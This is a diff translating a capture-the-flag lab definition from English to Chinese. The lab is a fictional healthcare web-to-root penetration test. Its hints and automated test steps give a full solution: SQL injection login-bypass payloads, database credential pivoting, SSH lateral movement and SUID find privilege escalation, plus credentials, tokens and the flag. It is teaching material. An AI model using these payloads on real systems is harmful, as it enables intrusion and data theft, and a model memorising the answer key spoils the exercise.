@@ -1,5 +1,5 @@
-name: "MedCore Health Systems: Full Web-to-Root Compromise"
-description: "MedCore Health Systems runs a clinical data platform with a hidden admin portal, a backend database, and an internal processing server. Chain together directory enumeration, SQL injection, database pivoting, lateral movement, and privilege escalation to prove full compromise across all three systems."
+name: "MedCore Health Systems：从 Web 到 root 的完整攻击链"
+description: "MedCore Health Systems 的临床数据平台包含隐藏管理门户、后端数据库和内部处理服务器。串联目录枚举、SQL 注入、数据库跳转、横向移动和权限提升，验证三个系统的完整攻击链。"
 
 difficulty: advanced
 category: web
@@ -12,82 +12,73 @@ workbook: "wiki/range/webpt/CH_WEB03_Web_Attack_Chains/01_Full_Web_to_Root/"
 flag: "OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}"
 
 objectives:
-  - Enumerate the web application and discover hidden administrative endpoints
-  - Identify and exploit a SQL injection vulnerability to bypass authentication
-  - Extract database credentials from the authenticated dashboard
-  - Connect to the backend MySQL database and retrieve assessment tokens
-  - Discover SSH credentials stored in the database
-  - Pivot laterally to the internal server via SSH
-  - Escalate privileges on the internal server using a SUID binary
-  - Collect all four assessment markers and assemble the complete flag
-  - "Flag format: OCR{SQLi_Database_SSH_PrivEscalation}"
+  - 枚举 Web 应用并发现隐藏的管理接口
+  - 识别并利用 SQL 注入漏洞绕过身份认证
+  - 从登录后的仪表盘提取数据库凭据
+  - 连接后端 MySQL 数据库并取得评估令牌
+  - 找到数据库中保存的 SSH 凭据
+  - 通过 SSH 横向移动至内部服务器
+  - 利用 SUID 程序在内部服务器上提升权限
+  - 收集全部四个评估标记并拼出完整 Flag
+  - "Flag 格式：OCR{SQLi_Database_SSH_PrivEscalation}"
 
 scenario: |
-  MedCore Health Systems is a healthcare IT company based in Portland, Oregon.
-  They operate a clinical data platform that connects regional hospitals and
-  clinics for patient record exchange. The company is preparing for a HITRUST
-  certification audit and has engaged your firm, Blackridge Security, for a
-  full-scope penetration test.
+  MedCore Health Systems 是一家位于美国俄勒冈州波特兰的医疗 IT 公司。
+  他们运营临床数据平台，连接地区医院和诊所，以交换患者记录。
+  公司正在准备 HITRUST 认证审核，并聘请你所在的 Blackridge Security
+  开展全面渗透测试。
 
-  Your point of contact is Dr. Sarah Okafor (Chief Information Security Officer):
-  "We have a public-facing web portal that our partner clinics use to access
-  patient data. Behind that sits a MySQL database and an internal processing
-  server that handles data transformations. The web portal is the only system
-  exposed to the network. The database and internal server should be completely
-  unreachable from outside our application tier."
+  联系人、首席信息安全官 Sarah Okafor 博士说明：“合作诊所通过公开的 Web 门户
+  访问患者数据。其后是 MySQL 数据库和负责数据转换的内部处理服务器。
+  只有 Web 门户应该对网络开放；应用层之外不应直接访问数据库和内部服务器。”
 
-  This is a comprehensive challenge that combines every web exploitation and
-  post-exploitation technique from Weeks 9 and 10. Three target servers make
-  up the engagement scope. Four assessment markers are distributed across the
-  infrastructure. Retrieve all four to demonstrate full compromise.
+  这是综合挑战，结合第 9、10 周学习的 Web 漏洞利用和后渗透技术。
+  评估范围涵盖三台目标服务器，四个评估标记分布在不同系统中。
+  取得全部标记，证明完整攻击链。
 
-  No hints are available for the first 30 minutes. This is a test.
+  前 30 分钟没有提示。这是一项测试。
 
 credentials:
   - username: "admin"
     password: "M3dC0r3_Adm1n#"
     role: "portal"
-    description: "Portal admin credentials (extracted via SQL injection)"
+    description: "门户管理员凭据（通过 SQL 注入提取）"
   - username: "mdc_admin"
     password: "Mdc_DB_Pr0d#2025"
     role: "db"
-    description: "MySQL admin credentials (discovered on dashboard)"
+    description: "MySQL 管理员凭据（在仪表盘中发现）"
   - username: "svcproc"
     password: "Pr0c_SSH_2025#"
     role: "ssh"
-    description: "SSH credentials for internal server (found in database)"
+    description: "内部服务器 SSH 凭据（在数据库中发现）"
 
 hints:
   - text: |
-      Start with the web server. Check for common files that reveal hidden
-      paths. robots.txt is always worth checking. Then use gobuster with
-      /usr/share/wordlists/dirb/common.txt to confirm and discover additional
-      endpoints. One of the hidden paths leads to an administrative login form.
+      从 Web 服务器入手，检查可能暴露隐藏路径的常见文件，包括 robots.txt。
+      然后使用 gobuster 和 /usr/share/wordlists/dirb/common.txt 验证并发现
+      更多接口。其中一个隐藏路径通向管理登录表单。
     unlock_after_minutes: 30
   - text: |
-      The admin portal login form is vulnerable to SQL injection in the
-      username field. The application uses string concatenation to build its
-      query and only checks whether the query returned a row. The query selects
-      five columns: id, username, password, email, and role. A simple
-      ' OR 1=1-- - may work, or use a UNION-based injection to fabricate a
-      row. The password field can be anything.
+      管理门户登录表单的 username 字段存在 SQL 注入漏洞。应用通过字符串拼接
+      构造查询，并且只检查查询是否返回一行。查询选择五列：id、username、
+      password、email 和 role。可以尝试 ' OR 1=1-- -，或使用基于 UNION
+      的注入构造一行。password 字段可填写任意内容。
     unlock_after_minutes: 45
   - text: |
-      UNION payload for the username field:
+      username 字段的 UNION 注入内容：
       ' UNION SELECT 1,'admin','x','admin@medcore.com','admin'-- -
-      Put anything in the password field. The dashboard shows Token 1 and
-      database credentials. Use the DB credentials to query the audit_tokens
-      table for Token 2. Also query the system_config table. It contains SSH
-      credentials for the internal server. SSH in as svcproc, then enumerate
-      SUID binaries with: find / -perm -4000 -type f 2>/dev/null
-      Use the SUID find binary: find . -exec cat /root/flag.txt \; -quit
-      Tokens: dashboard=1nj3ct, DB=d4t4b4s3, SSH home=p1v0t, root=r00t3d
+      password 字段可填写任意内容。仪表盘显示令牌 1 和数据库凭据。
+      使用数据库凭据查询 audit_tokens 表，取得令牌 2；再查询 system_config 表，
+      找到内部服务器的 SSH 凭据。以 svcproc 身份登录后，枚举 SUID 程序：
+      find / -perm -4000 -type f 2>/dev/null
+      利用具有 SUID 权限的 find：find . -exec cat /root/flag.txt \; -quit
+      令牌：仪表盘=1nj3ct、数据库=d4t4b4s3、SSH 主目录=p1v0t、root=r00t3d
     unlock_after_minutes: 60
 
 topology:
   nodes:
     - id: "webapp"
-      label: "Web Application"
+      label: "Web 应用"
       type: "server"
       ip_offset: "18"
       ports: [80]
@@ -95,7 +86,7 @@ topology:
       x: 2
       y: 1
     - id: "dbserver"
-      label: "Database Server"
+      label: "数据库服务器"
       type: "database"
       ip_offset: "39"
       ports: [3306]
@@ -103,7 +94,7 @@ topology:
       x: 4
       y: 1
     - id: "internal"
-      label: "Internal Processing Server"
+      label: "内部处理服务器"
       type: "server"
       ip_offset: "52"
       ports: [22]
@@ -134,43 +125,43 @@ topology:
 
 test:
   steps:
-    - name: "Web application responds on port 80"
+    - name: "Web 应用在 80 端口响应"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/"
       expect: "200"
 
-    - name: "Robots.txt reveals hidden admin portal path"
+    - name: "robots.txt 暴露隐藏的管理门户路径"
       command: "curl -s http://{target.webapp}/robots.txt"
       expect: "/admin-portal/"
 
-    - name: "SQL injection bypasses login authentication"
+    - name: "SQL 注入绕过登录认证"
       command: "curl -s -c /tmp/mdc-jar -d \"username=' UNION SELECT 1,'admin','x','admin@medcore.com','admin'-- -&password=x\" -L http://{target.webapp}/admin-portal/login 2>&1"
       expect: "1nj3ct"
       timeout: 15
 
-    - name: "Dashboard displays first assessment token"
+    - name: "仪表盘显示第一个评估令牌"
       command: "curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard 2>&1 | grep -o '1nj3ct'"
       expect: "1nj3ct"
 
-    - name: "MySQL query extracts second token from audit_tokens table"
+    - name: "MySQL 查询从 audit_tokens 表提取第二个令牌"
       command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM audit_tokens WHERE name=\"assessment\"' 2>&1"
       expect: "d4t4b4s3"
       timeout: 20
 
-    - name: "SSH credentials discoverable in database system_config table"
+    - name: "数据库 system_config 表中可找到 SSH 凭据"
       command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM system_config WHERE key_name=\"PROC_SSH_PASS\"' 2>&1"
       expect: "Pr0c_SSH_2025#"
       timeout: 20
 
-    - name: "Pivot to internal server and read token 3"
+    - name: "横向移动至内部服务器并读取令牌 3"
       command: "sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'cat /home/svcproc/marker.txt' 2>/dev/null"
       expect: "p1v0t"
       timeout: 15
 
-    - name: "Escalate privileges via SUID find and read token 4"
+    - name: "利用 SUID find 提权并读取令牌 4"
       command: "sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'find . -exec cat /root/flag.txt \\; -quit' 2>/dev/null"
       expect: "r00t3d"
       timeout: 15
 
-    - name: "Verify complete flag"
+    - name: "验证完整 Flag"
       command: "echo 'OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}'"
       expect: "OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}"
